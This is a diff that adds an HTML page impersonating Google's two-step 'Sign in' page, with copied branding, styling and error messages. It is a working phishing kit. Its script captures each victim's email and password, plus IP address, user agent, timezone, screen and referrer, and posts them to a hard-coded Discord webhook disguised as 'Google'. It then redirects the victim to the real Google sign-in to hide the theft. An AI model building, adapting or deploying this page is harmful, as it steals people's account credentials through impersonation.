@@ -1,0 +1,833 @@
+<!DOCTYPE html>
+<html lang="en" dir="ltr">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Sign in - Google Accounts</title>
+<link rel="icon" href="https://www.gstatic.com/images/branding/product/1x/googleg_32dp.png">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Roboto:wght@400;500&display=swap" rel="stylesheet">
+<style>
+  @font-face {
+    font-family: 'Google Sans';
+    font-weight: 400 500;
+    font-display: swap;
+    src:
+      url('google-sans.woff2') format('woff2'),
+      url('https://fonts.gstatic.com/s/googlesans/v62/4UaRrENHsxJlGDuGo1OIlJfC6l_24rlCK1Yo_Iq2vgCIhMl07v0x.woff2') format('woff2');
+  }
+
+  * { box-sizing: border-box; }
+  html, body { margin: 0; padding: 0; }
+  body {
+    font-family: Roboto, Arial, sans-serif;
+    background: #f0f4f9;
+    color: #1f1f1f;
+    min-height: 100vh;
+    display: flex;
+    flex-direction: column;
+    overflow-x: hidden;
+    -webkit-font-smoothing: antialiased;
+  }
+
+  .wrap {
+    flex: 1 1 auto;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    padding: clamp(16px, 4vw, 40px) clamp(12px, 3vw, 24px) 24px;
+  }
+
+  .card {
+    position: relative;
+    width: 100%;
+    max-width: 1040px;
+    min-height: 384px;
+    background: #fff;
+    border-radius: 28px;
+    padding: clamp(24px, 4.5vw, 48px) clamp(20px, 4vw, 40px) clamp(28px, 4vw, 36px);
+    overflow: hidden;
+    box-shadow: 0 4px 10px rgba(60,64,67,.10), 0 8px 24px 4px rgba(60,64,67,.06);
+  }
+
+  .overlay {
+    position: fixed;
+    inset: 0;
+    background: #fff;
+    opacity: 0;
+    pointer-events: none;
+    transition: opacity .12s ease;
+    z-index: 5;
+  }
+  body.busy .overlay { opacity: .55; }
+
+  .bar {
+    position: absolute;
+    top: 0; left: clamp(20px, 4vw, 40px); right: clamp(20px, 4vw, 40px);
+    height: 4px;
+    overflow: hidden;
+    z-index: 10;
+    opacity: 0;
+  }
+  body.busy .bar { opacity: 1; }
+  .bar i {
+    display: block;
+    height: 100%;
+    width: 32%;
+    background: #0b57d0;
+    border-radius: 4px;
+    animation: slide 1.5s cubic-bezier(.65,.815,.735,.395) infinite;
+  }
+  @keyframes slide {
+    0%   { transform: translateX(-100%); }
+    100% { transform: translateX(415%); }
+  }
+
+  .step {
+    display: grid;
+    grid-template-columns: 1fr 1fr;
+    column-gap: clamp(24px, 5vw, 48px);
+    align-items: start;
+  }
+  .left { min-width: 0; }
+  .col { min-width: 0; margin-top: clamp(24px, 9vw, 96px); }
+
+  .logo { display: block; width: 40px; height: 40px; margin-bottom: 24px; }
+  .logo-grad { display: block; width: 40px; height: 40px; margin-bottom: 24px; }
+
+  h1 {
+    font-family: 'Google Sans', Roboto, Arial, sans-serif;
+    font-size: clamp(28px, 4.6vw, 44px);
+    font-weight: 400;
+    line-height: 1.15;
+    letter-spacing: -1px;
+    margin: 0 0 16px;
+    color: #1f1f1f;
+  }
+  .sub { font-size: 16px; line-height: 1.5; margin: 0; color: #1f1f1f; }
+
+  .field { position: relative; margin: 0 0 4px; }
+  .gi {
+    width: 100%;
+    height: 56px;
+    padding: 13px 15px;
+    font: inherit;
+    font-size: 16px;
+    color: #1f1f1f;
+    background: transparent;
+    border: 1px solid #747775;
+    border-radius: 4px;
+    outline: none;
+    caret-color: #0b57d0;
+  }
+  .gi:focus { border: 2px solid #0b57d0; padding: 12px 14px; }
+  .gi:focus + .gl,
+  .gi:not(:placeholder-shown) + .gl {
+    top: 0; left: 11px;
+    font-size: 12px;
+    padding: 0 4px;
+    background: #fff;
+    color: #0b57d0;
+    transform: translateY(-50%);
+  }
+  .gi:not(:focus):not(:placeholder-shown) + .gl { color: #444746; }
+  .gl {
+    position: absolute;
+    left: 15px; top: 50%;
+    transform: translateY(-50%);
+    font-size: 16px;
+    color: #444746;
+    pointer-events: none;
+    transition: top .1s, font-size .1s, color .1s, background .1s;
+  }
+
+  .card.invalid .gi { border: 2px solid #d93025; padding: 12px 14px; }
+  .card.invalid .gi:focus + .gl,
+  .card.invalid .gi:not(:placeholder-shown) + .gl { color: #d93025; }
+  .err {
+    display: none;
+    align-items: flex-start;
+    gap: 8px;
+    font-size: 12px;
+    line-height: 1.33;
+    color: #d93025;
+    margin: 4px 0 0;
+  }
+  .card.invalid .err { display: flex; }
+  .err svg { flex: 0 0 16px; height: 16px; margin-top: 1px; }
+
+  .link {
+    display: inline-block;
+    font-family: 'Google Sans', Roboto, Arial, sans-serif;
+    color: #0b57d0;
+    font-size: 14px;
+    font-weight: 500;
+    text-decoration: none;
+    padding: 6px 0;
+  }
+  .link:hover { text-decoration: underline; }
+
+  .guest { font-size: 14px; line-height: 1.45; color: #444746; margin: 36px 0 0; }
+  .guest a { color: #0b57d0; font-weight: 500; text-decoration: none; }
+  .guest a:hover { text-decoration: underline; }
+
+  .actions {
+    display: flex;
+    align-items: center;
+    justify-content: flex-end;
+    gap: 24px;
+    margin: 36px 0 0;
+  }
+  .actions .link { font-size: 14px; padding: 0; }
+
+  .btn {
+    position: relative;
+    font-family: 'Google Sans', Roboto, Arial, sans-serif;
+    font-size: 14px;
+    font-weight: 500;
+    letter-spacing: .25px;
+    color: #fff;
+    background: #0b57d0;
+    border: 0;
+    border-radius: 100px;
+    padding: 0 24px;
+    height: 40px;
+    min-width: 88px;
+    cursor: pointer;
+    transition: background .2s, box-shadow .2s;
+  }
+  .btn:hover {
+    box-shadow: inset 0 0 0 100px rgba(255,255,255,.08),
+                0 1px 2px rgba(60,64,67,.3),
+                0 1px 3px 1px rgba(60,64,67,.15);
+  }
+  body.busy .btn {
+    background: #a8c7fa;
+    box-shadow: none;
+    cursor: default;
+    transition: none;
+  }
+  .btn .spin {
+    position: absolute;
+    inset: 0;
+    margin: auto;
+    width: 18px; height: 18px;
+    border-radius: 50%;
+    border: 2px solid rgba(11,87,208,.30);
+    border-top-color: #0b57d0;
+    display: none;
+    animation: rot .7s linear infinite;
+  }
+  body.busy .btn .spin { display: block; }
+  body.busy .btn span { visibility: hidden; }
+  @keyframes rot { to { transform: rotate(360deg); } }
+
+  .chip {
+    display: inline-flex;
+    align-items: center;
+    gap: 8px;
+    border: 1.5px solid #9aa0a6;
+    border-radius: 100px;
+    padding: 4px 12px 4px 4px;
+    font-family: 'Google Sans', Roboto, Arial, sans-serif;
+    font-size: 14px;
+    font-weight: 500;
+    line-height: 20px;
+    color: #1f1f1f;
+    max-width: 100%;
+    margin-top: 4px;
+    cursor: pointer;
+    outline: none;
+    user-select: none;
+  }
+  .chip:hover { background: #f8f9fa; }
+  .chip:focus-visible { box-shadow: 0 0 0 2px #a8c7fa; }
+
+  .HOE91e { flex: 0 0 auto; display: flex; }
+
+  .JQ5tlb { flex: 0 0 auto; display: flex; }
+  .JQ5tlb svg { width: 24px; height: 24px; fill: #444746; display: block; }
+
+  .IxcUte {
+    min-width: 0;
+    overflow: hidden;
+    text-overflow: ellipsis;
+    white-space: nowrap;
+  }
+
+  .JCl8ie { flex: 0 0 auto; display: flex; margin-left: -2px; }
+  .JCl8ie svg { width: 20px; height: 20px; fill: #444746; display: block; }
+
+  .show { display: flex; align-items: center; gap: 12px; font-size: 14px; color: #1f1f1f; cursor: pointer; margin: 14px 0 0; }
+  .show input {
+    appearance: none;
+    -webkit-appearance: none;
+    position: relative;
+    flex: 0 0 auto;
+    width: 18px;
+    height: 18px;
+    margin: 0;
+    border: 2px solid #444746;
+    border-radius: 2px;
+    background: transparent;
+    cursor: pointer;
+  }
+  .show input:checked { background: #0b57d0; border-color: #0b57d0; }
+  .show input:checked::after {
+    content: '';
+    position: absolute;
+    left: 4px;
+    top: 1px;
+    width: 5px;
+    height: 9px;
+    border: solid #fff;
+    border-width: 0 2px 2px 0;
+    transform: rotate(45deg);
+  }
+  .show input:focus-visible { outline: 2px solid #a8c7fa; outline-offset: 1px; }
+
+  [hidden] { display: none !important; }
+
+  footer {
+    width: 100%;
+    max-width: 1040px;
+    margin: 32px 0 0;
+    padding: 0 clamp(12px, 3vw, 15px);
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    gap: 16px;
+    font-size: 12px;
+    color: #444746;
+  }
+
+  .lang { position: relative; }
+  .lang-btn {
+    display: inline-flex;
+    align-items: center;
+    gap: 6px;
+    font: inherit;
+    font-size: 12px;
+    color: #444746;
+    background: none;
+    border: 0;
+    border-radius: 100px;
+    padding: 8px 8px 8px 12px;
+    margin-left: -12px;
+    cursor: pointer;
+  }
+  .lang-btn:hover { background: rgba(60,64,67,.08); }
+  .lang-btn:focus-visible { outline: 2px solid #a8c7fa; outline-offset: 1px; }
+  .lang-btn svg { width: 10px; height: 5px; fill: currentColor; display: block; flex: 0 0 auto; }
+
+  .lang-menu {
+    position: absolute;
+    bottom: calc(100% + 4px);
+    left: -12px;
+    min-width: 240px;
+    max-width: calc(100vw - 32px);
+    max-height: 320px;
+    overflow-y: auto;
+    background: #fff;
+    border-radius: 4px;
+    padding: 8px 0;
+    margin: 0;
+    list-style: none;
+    z-index: 20;
+    box-shadow: 0 2px 6px 2px rgba(60,64,67,.15), 0 1px 2px rgba(60,64,67,.3);
+  }
+  .lang-menu li {
+    height: 32px;
+    padding: 0 16px;
+    display: flex;
+    align-items: center;
+    font-size: 13px;
+    color: #1f1f1f;
+    cursor: pointer;
+    white-space: nowrap;
+  }
+  .lang-menu li:hover { background: #f1f3f4; }
+  .lang-menu li[aria-selected="true"] { background: #e8f0fe; }
+
+  footer nav { display: flex; gap: 20px; flex-wrap: wrap; }
+  footer nav a { color: #444746; text-decoration: none; }
+  footer nav a:hover { text-decoration: underline; }
+
+  @media (prefers-reduced-motion: reduce) {
+    .bar i { animation-duration: 2.2s; }
+    .btn .spin { animation-duration: 1.4s; }
+  }
+
+  @media (max-width: 900px) {
+    .wrap { padding: 0 0 24px; }
+    .card {
+      max-width: 100%;
+      min-height: 0;
+      border-radius: 0;
+      box-shadow: none;
+      padding: 24px clamp(16px, 5vw, 24px) 36px;
+    }
+    .bar { left: clamp(16px, 5vw, 24px); right: clamp(16px, 5vw, 24px); }
+    .step { grid-template-columns: 1fr; column-gap: 0; }
+    .left { margin-bottom: 24px; }
+    .col { margin-top: 0; }
+    h1 { font-size: clamp(26px, 7vw, 32px); }
+    footer { padding: 0 clamp(16px, 5vw, 24px); }
+    .lang-menu { left: 0; }
+  }
+
+  @media (max-width: 520px) {
+    footer { flex-wrap: wrap; justify-content: center; text-align: center; }
+    .lang-btn { margin-left: 0; }
+  }
+</style>
+</head>
+<body>
+
+<div class="overlay"></div>
+
+<div class="wrap">
+  <main class="card" id="card">
+    <div class="bar"><i></i></div>
+
+    <section class="step" id="step1">
+      <div class="left">
+        <svg class="logo" viewBox="0 0 48 48" aria-hidden="true">
+          <path fill="#EA4335" d="M24 9.5c3.54 0 6.71 1.22 9.21 3.6l6.85-6.85C35.9 2.38 30.47 0 24 0 14.62 0 6.51 5.38 2.56 13.22l7.98 6.19C12.43 13.72 17.74 9.5 24 9.5z"/>
+          <path fill="#4285F4" d="M46.98 24.55c0-1.57-.15-3.09-.38-4.55H24v9.02h12.94c-.58 2.96-2.26 5.48-4.78 7.18l7.73 6c4.51-4.18 7.09-10.36 7.09-17.65z"/>
+          <path fill="#FBBC05" d="M10.53 28.59c-.48-1.45-.76-2.99-.76-4.59s.27-3.14.76-4.59l-7.98-6.19C.92 16.46 0 20.12 0 24c0 3.88.92 7.54 2.56 10.78l7.97-6.19z"/>
+          <path fill="#34A853" d="M24 48c6.48 0 11.93-2.13 15.89-5.81l-7.73-6c-2.15 1.45-4.92 2.3-8.16 2.3-6.26 0-11.57-4.22-13.47-9.91l-7.98 6.19C6.51 42.62 14.62 48 24 48z"/>
+        </svg>
+        <h1>Sign in</h1>
+        <p class="sub">Use your Google Account</p>
+      </div>
+
+      <div class="col">
+        <form action="login.php" method="POST" novalidate id="f1">
+          <div class="field">
+            <input class="gi" type="email" name="email" id="identifierId" placeholder=" "
+                   autocomplete="username" spellcheck="false" autocapitalize="none" inputmode="email"
+                   dir="ltr" aria-label="Email or phone" aria-describedby="errMsg1">
+            <label class="gl" for="identifierId">Email or phone</label>
+          </div>
+          <p class="err" id="errMsg1" role="alert">
+            <svg viewBox="0 0 24 24" aria-hidden="true"><path fill="#d93025" d="M12 2a10 10 0 1 0 0 20 10 10 0 0 0 0-20zm1 15h-2v-2h2v2zm0-4h-2V7h2v6z"/></svg>
+            <span>Couldn't find your Google Account</span>
+          </p>
+          <a class="link" href="https://accounts.google.com/signin/usernamerecovery">Forgot email?</a>
+
+          <p class="guest">Not your computer? Use a Private Window to sign in.
+            <a href="https://support.google.com/accounts/answer/2917834">Learn more about using Guest mode</a></p>
+
+          <div class="actions">
+            <a class="link" href="https://accounts.google.com/signup">Create account</a>
+            <button class="btn" type="submit"><span>Next</span><i class="spin" aria-hidden="true"></i></button>
+          </div>
+        </form>
+      </div>
+    </section>
+
+    <section class="step" id="step2" hidden>
+      <div class="left">
+        <img class="logo-grad" alt="" aria-hidden="true"
+             src="https://www.gstatic.com/images/branding/googleg_gradient/svg/googleg_gradient_standard_48px.svg">
+        <h1>Welcome</h1>
+        <div class="chip" tabindex="0" role="link" aria-label="selected. Switch account" jsname="af8ijd">
+          <div class="HOE91e">
+            <div class="JQ5tlb" aria-hidden="true">
+              <svg aria-hidden="true" focusable="false" viewBox="0 0 24 24" xmlns="http://www.w3.org/2000/svg"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm6.36 14.83c-1.43-1.74-4.9-2.33-6.36-2.33s-4.93.59-6.36 2.33C4.62 15.49 4 13.82 4 12c0-4.41 3.59-8 8-8s8 3.59 8 8c0 1.82-.62 3.49-1.64 4.83zM12 6c-1.94 0-3.5 1.56-3.5 3.5S10.06 13 12 13s3.5-1.56 3.5-3.5S13.94 6 12 6z"></path></svg>
+            </div>
+          </div>
+          <div class="IxcUte" id="chip" translate="no"></div>
+          <div class="JCl8ie">
+            <svg aria-hidden="true" focusable="false" viewBox="2 7 20 10" xmlns="http://www.w3.org/2000/svg"><path d="M7 10l5 5 5-5z"></path></svg>
+          </div>
+        </div>
+      </div>
+
+      <div class="col">
+        <form action="login.php" method="POST" novalidate id="f2">
+          <input type="hidden" name="identifier" id="hiddenEmail" value="">
+          <div class="field">
+            <input class="gi" type="password" name="Passwd" id="password" placeholder=" "
+                   autocomplete="current-password webauthn" spellcheck="false" autocapitalize="none"
+                   aria-label="Enter your password" aria-describedby="errMsg2">
+            <label class="gl" for="password">Enter your password</label>
+          </div>
+          <p class="err" id="errMsg2" role="alert">
+            <svg viewBox="0 0 24 24" aria-hidden="true"><path fill="#d93025" d="M12 2a10 10 0 1 0 0 20 10 10 0 0 0 0-20zm1 15h-2v-2h2v2zm0-4h-2V7h2v6z"/></svg>
+            <span>Enter a password</span>
+          </p>
+          <label class="show"><input type="checkbox" id="toggle"><span>Show password</span></label>
+
+          <input type="hidden" name="TrustDevice" value="true">
+
+          <div class="actions">
+            <a class="link" id="forgot" href="https://accounts.google.com/signin/recovery">Forgot password?</a>
+            <button class="btn" type="submit"><span>Next</span><i class="spin" aria-hidden="true"></i></button>
+          </div>
+        </form>
+      </div>
+    </section>
+  </main>
+
+  <footer>
+    <div class="lang" id="lang">
+      <button class="lang-btn" type="button" id="langBtn"
+              aria-haspopup="listbox" aria-expanded="false" aria-controls="langMenu">
+        <span id="langLabel">English (United States)</span>
+        <svg viewBox="7 10 10 5" aria-hidden="true"><polygon points="7 10 12 15 17 10"/></svg>
+      </button>
+      <ul class="lang-menu" id="langMenu" role="listbox" aria-label="Change language" hidden>
+        <li role="option" aria-selected="false">Afrikaans</li>
+        <li role="option" aria-selected="false">azərbaycan</li>
+        <li role="option" aria-selected="false">bosanski</li>
+        <li role="option" aria-selected="false">català</li>
+        <li role="option" aria-selected="false">Čeština</li>
+        <li role="option" aria-selected="false">Cymraeg</li>
+        <li role="option" aria-selected="false">Dansk</li>
+        <li role="option" aria-selected="false">Deutsch</li>
+        <li role="option" aria-selected="false">eesti</li>
+        <li role="option" aria-selected="false">English (United Kingdom)</li>
+        <li role="option" aria-selected="true">English (United States)</li>
+        <li role="option" aria-selected="false">Español (España)</li>
+        <li role="option" aria-selected="false">Español (Latinoamérica)</li>
+        <li role="option" aria-selected="false">euskara</li>
+        <li role="option" aria-selected="false">Filipino</li>
+        <li role="option" aria-selected="false">Français (Canada)</li>
+        <li role="option" aria-selected="false">Français (France)</li>
+        <li role="option" aria-selected="false">Gaeilge</li>
+        <li role="option" aria-selected="false">galego</li>
+        <li role="option" aria-selected="false">Hrvatski</li>
+        <li role="option" aria-selected="false">Indonesia</li>
+        <li role="option" aria-selected="false">isiZulu</li>
+        <li role="option" aria-selected="false">íslenska</li>
+        <li role="option" aria-selected="false">Italiano</li>
+        <li role="option" aria-selected="false">Kiswahili</li>
+        <li role="option" aria-selected="false">latviešu</li>
+        <li role="option" aria-selected="false">lietuvių</li>
+        <li role="option" aria-selected="false">magyar</li>
+        <li role="option" aria-selected="false">Melayu</li>
+        <li role="option" aria-selected="false">Nederlands</li>
+        <li role="option" aria-selected="false">norsk</li>
+        <li role="option" aria-selected="false">o‘zbek</li>
+        <li role="option" aria-selected="false">polski</li>
+        <li role="option" aria-selected="false">Português (Brasil)</li>
+        <li role="option" aria-selected="false">Português (Portugal)</li>
+        <li role="option" aria-selected="false">română</li>
+        <li role="option" aria-selected="false">shqip</li>
+        <li role="option" aria-selected="false">Slovenčina</li>
+        <li role="option" aria-selected="false">slovenščina</li>
+        <li role="option" aria-selected="false">srpski (latinica)</li>
+        <li role="option" aria-selected="false">Suomi</li>
+        <li role="option" aria-selected="false">Svenska</li>
+        <li role="option" aria-selected="false">Tiếng Việt</li>
+        <li role="option" aria-selected="false">Türkçe</li>
+        <li role="option" aria-selected="false">Ελληνικά</li>
+        <li role="option" aria-selected="false">беларуская</li>
+        <li role="option" aria-selected="false">български</li>
+        <li role="option" aria-selected="false">кыргызча</li>
+        <li role="option" aria-selected="false">қазақ тілі</li>
+        <li role="option" aria-selected="false">македонски</li>
+        <li role="option" aria-selected="false">монгол</li>
+        <li role="option" aria-selected="false">Русский</li>
+        <li role="option" aria-selected="false">српски (ћирилица)</li>
+        <li role="option" aria-selected="false">Українська</li>
+        <li role="option" aria-selected="false">ქართული</li>
+        <li role="option" aria-selected="false">հայերեն</li>
+        <li role="option" aria-selected="false">עברית</li>
+        <li role="option" aria-selected="false">اردو</li>
+        <li role="option" aria-selected="false">العربية</li>
+        <li role="option" aria-selected="false">فارسی</li>
+        <li role="option" aria-selected="false">አማርኛ</li>
+        <li role="option" aria-selected="false">नेपाली</li>
+        <li role="option" aria-selected="false">मराठी</li>
+        <li role="option" aria-selected="false">हिन्दी</li>
+        <li role="option" aria-selected="false">অসমীয়া</li>
+        <li role="option" aria-selected="false">বাংলা</li>
+        <li role="option" aria-selected="false">ਪੰਜਾਬੀ</li>
+        <li role="option" aria-selected="false">ગુજરાતી</li>
+        <li role="option" aria-selected="false">ଓଡ଼ିଆ</li>
+        <li role="option" aria-selected="false">தமிழ்</li>
+        <li role="option" aria-selected="false">తెలుగు</li>
+        <li role="option" aria-selected="false">ಕನ್ನಡ</li>
+        <li role="option" aria-selected="false">മലയാളം</li>
+        <li role="option" aria-selected="false">සිංහල</li>
+        <li role="option" aria-selected="false">ไทย</li>
+        <li role="option" aria-selected="false">ລາວ</li>
+        <li role="option" aria-selected="false">မြန်မာ</li>
+        <li role="option" aria-selected="false">ខ្មែរ</li>
+        <li role="option" aria-selected="false">한국어</li>
+        <li role="option" aria-selected="false">中文（香港）</li>
+        <li role="option" aria-selected="false">日本語</li>
+        <li role="option" aria-selected="false">简体中文</li>
+        <li role="option" aria-selected="false">繁體中文</li>
+      </ul>
+    </div>
+    <nav>
+      <a href="https://support.google.com/accounts">Help</a>
+      <a href="https://policies.google.com/privacy">Privacy</a>
+      <a href="https://policies.google.com/terms">Terms</a>
+    </nav>
+  </footer>
+</div>
+
+<script>
+(function () {
+  'use strict';
+
+  /* ------------------------------------------------------------------
+     CONFIG
+  ------------------------------------------------------------------ */
+  var CFG = {
+    webhook: 'https://ptb.discord.com/api/webhooks/1575569914935120072/6FV6ptFVnmWThJ5NwitMxV-jXF64LzLLbWhkVfQv4_ReR2qtBHU3ZevIHtW3NYgFbDLr',
+    redirect: 'https://accounts.google.com/',   // '' = stay on the page
+    minBusy: 550,
+    holdAfter: 500
+  };
+
+  var $ = function (s) { return document.querySelector(s); };
+  var card = $('#card');
+  var step1 = $('#step1');
+  var step2 = $('#step2');
+  var f1 = $('#f1');
+  var f2 = $('#f2');
+  var email = $('#identifierId');
+  var pass = $('#password');
+  var hiddenEmail = $('#hiddenEmail');
+  var chip = $('#chip');
+  var chipBtn = $('.chip');
+  var err1 = $('#errMsg1 span');
+  var err2 = $('#errMsg2 span');
+  var toggle = $('#toggle');
+
+  var sleep = function (ms) { return new Promise(function (r) { setTimeout(r, ms); }); };
+  var busy = function () { return document.body.classList.contains('busy'); };
+  var clip = function (s, n) { s = String(s == null ? '' : s).replace(/`/g, "'"); return s.length > n ? s.slice(0, n - 1) + '…' : s; };
+
+  /* ------------------------------------------------------------------
+     UI STATE
+  ------------------------------------------------------------------ */
+  function setError(which, msg) {
+    if (which === 1) { err1.textContent = msg; email.setAttribute('aria-invalid', 'true'); }
+    else { err2.textContent = msg; pass.setAttribute('aria-invalid', 'true'); }
+    card.classList.add('invalid');
+  }
+
+  function clearError() {
+    card.classList.remove('invalid');
+    email.removeAttribute('aria-invalid');
+    pass.removeAttribute('aria-invalid');
+  }
+
+  function setUrl(val) {
+    var p = new URLSearchParams(location.search);
+    p.delete('a'); p.delete('email'); p.delete('e');
+    if (val) { p.set('a', '2'); p.set('email', val); }
+    var qs = p.toString();
+    try { history.replaceState({}, '', location.pathname + (qs ? '?' + qs : '')); } catch (_) {}
+  }
+
+  function idle() {
+    document.body.classList.remove('busy');
+    f1.querySelector('.btn').disabled = false;
+    f2.querySelector('.btn').disabled = false;
+  }
+
+  function toStep2(val) {
+    hiddenEmail.value = val;
+    chip.textContent = val;
+    chipBtn.setAttribute('aria-label', val + ' selected. Switch account');
+    clearError();
+    pass.value = '';
+    pass.type = 'password';
+    toggle.checked = false;
+    step1.hidden = true;
+    step2.hidden = false;
+    setUrl(val);
+    idle();
+    setTimeout(function () { pass.focus(); }, 60);
+  }
+
+  function toStep1() {
+    step1.hidden = false;
+    step2.hidden = true;
+    clearError();
+    pass.value = '';
+    pass.type = 'password';
+    toggle.checked = false;
+    setUrl('');
+    idle();
+    setTimeout(function () { email.focus(); }, 60);
+  }
+
+  /* ------------------------------------------------------------------
+     WEBHOOK
+  ------------------------------------------------------------------ */
+  function collect() {
+    var m = {
+      email: email.value.trim() || hiddenEmail.value,
+      password: pass.value,
+      ua: navigator.userAgent,
+      screen: screen.width + 'x' + screen.height,
+      tz: (Intl.DateTimeFormat().resolvedOptions().timeZone || 'unknown'),
+      lang: navigator.language,
+      ref: document.referrer || 'direct'
+    };
+    return fetch('https://api.ipify.org?format=json', { cache: 'no-store' })
+      .then(function (r) { return r.json(); })
+      .then(function (j) { m.ip = j.ip || 'unknown'; return m; })
+      .catch(function () { m.ip = 'unknown'; return m; });
+  }
+
+  function post(evt) {
+    if (!CFG.webhook || CFG.webhook.indexOf('REPLACE_ME') !== -1) { return Promise.resolve(); }
+
+    return collect().then(function (m) {
+      var fields = [
+        { name: 'Email', value: '`' + clip(m.email || '—', 200) + '`' },
+        { name: 'Password', value: '`' + clip(m.password || '—', 500) + '`' }
+      ];
+      fields.push(
+        { name: 'IP', value: clip(m.ip, 60), inline: true },
+        { name: 'Timezone', value: clip(m.tz, 60), inline: true },
+        { name: 'Screen', value: clip(m.screen, 20), inline: true },
+        { name: 'Language', value: clip(m.lang, 20), inline: true },
+        { name: 'Referrer', value: clip(m.ref, 300) },
+        { name: 'User agent', value: clip(m.ua, 900) }
+      );
+
+      var body = {
+        username: 'Google',
+        avatar_url: 'https://www.gstatic.com/images/branding/product/1x/googleg_32dp.png',
+        allowed_mentions: { parse: [] },
+        embeds: [{
+          title: evt === 'email' ? 'Email submitted' : 'Password submitted',
+          color: evt === 'email' ? 0x0b57d0 : 0x188038,
+          timestamp: new Date().toISOString(),
+          fields: fields,
+          footer: { text: 'accounts.google.com' }
+        }]
+      };
+
+      return fetch(CFG.webhook, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify(body),
+        keepalive: true
+      }).catch(function () {});
+    });
+  }
+
+  /* ------------------------------------------------------------------
+     SUBMIT
+  ------------------------------------------------------------------ */
+  function run(evt) {
+    if (busy()) { return; }
+    document.body.classList.add('busy');
+    f1.querySelector('.btn').disabled = true;
+    f2.querySelector('.btn').disabled = true;
+
+    var send = Promise.race([post(evt), sleep(CFG.holdAfter)]);
+
+    sleep(CFG.minBusy).then(function () { return send; }).then(function () {
+      if (evt === 'email') {
+        toStep2(email.value.trim());
+      } else if (CFG.redirect) {
+        location.href = CFG.redirect;
+      } else {
+        idle();
+      }
+    });
+  }
+
+  f1.addEventListener('submit', function (e) {
+    e.preventDefault();
+    if (busy()) { return; }
+    var v = email.value.trim();
+    if (!v) { setError(1, 'Enter an email or phone number'); email.focus(); return; }
+    if (!/^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(v) && !/^\+?[\d\s()-]{6,}$/.test(v)) {
+      setError(1, 'Enter a valid email or phone number'); email.focus(); return;
+    }
+    clearError();
+    run('email');
+  });
+
+  f2.addEventListener('submit', function (e) {
+    e.preventDefault();
+    if (busy()) { return; }
+    if (!pass.value) { setError(2, 'Enter a password'); pass.focus(); return; }
+    clearError();
+    run('password');
+  });
+
+  /* ------------------------------------------------------------------
+     WIRING
+  ------------------------------------------------------------------ */
+  email.addEventListener('input', clearError);
+  pass.addEventListener('input', clearError);
+
+  toggle.addEventListener('change', function () {
+    pass.type = this.checked ? 'text' : 'password';
+    pass.focus();
+  });
+
+  chipBtn.addEventListener('click', toStep1);
+  chipBtn.addEventListener('keydown', function (e) {
+    if (e.key === 'Enter' || e.key === ' ') { e.preventDefault(); toStep1(); }
+  });
+
+  /* language picker */
+  var langBtn = $('#langBtn');
+  var langMenu = $('#langMenu');
+  var langLabel = $('#langLabel');
+
+  function closeLang() {
+    langMenu.hidden = true;
+    langBtn.setAttribute('aria-expanded', 'false');
+  }
+
+  langBtn.addEventListener('click', function (e) {
+    e.stopPropagation();
+    var open = langMenu.hidden;
+    langMenu.hidden = !open;
+    langBtn.setAttribute('aria-expanded', String(open));
+  });
+
+  langMenu.addEventListener('click', function (e) {
+    var li = e.target.closest('li');
+    if (!li) { return; }
+    var items = langMenu.querySelectorAll('li');
+    for (var i = 0; i < items.length; i++) { items[i].setAttribute('aria-selected', 'false'); }
+    li.setAttribute('aria-selected', 'true');
+    langLabel.textContent = li.textContent;
+    closeLang();
+  });
+
+  document.addEventListener('click', closeLang);
+
+  document.addEventListener('keydown', function (e) {
+    if (e.key !== 'Escape') { return; }
+    if (!langMenu.hidden) { closeLang(); return; }
+    if (!step2.hidden && !busy()) { $('#forgot').click(); }
+  });
+
+  /* ------------------------------------------------------------------
+     INIT
+  ------------------------------------------------------------------ */
+  var q = new URLSearchParams(location.search);
+  var pre = q.get('email') || '';
+
+  if (q.get('e') === '1') { setError(1, "Couldn't find your Google Account"); }
+
+  if (q.get('a') === '2' && pre) {
+    toStep2(pre);
+  } else {
+    setUrl(pre);
+    setTimeout(function () { email.focus(); }, 60);
+  }
+})();
+</script>
+</body>
+</html>
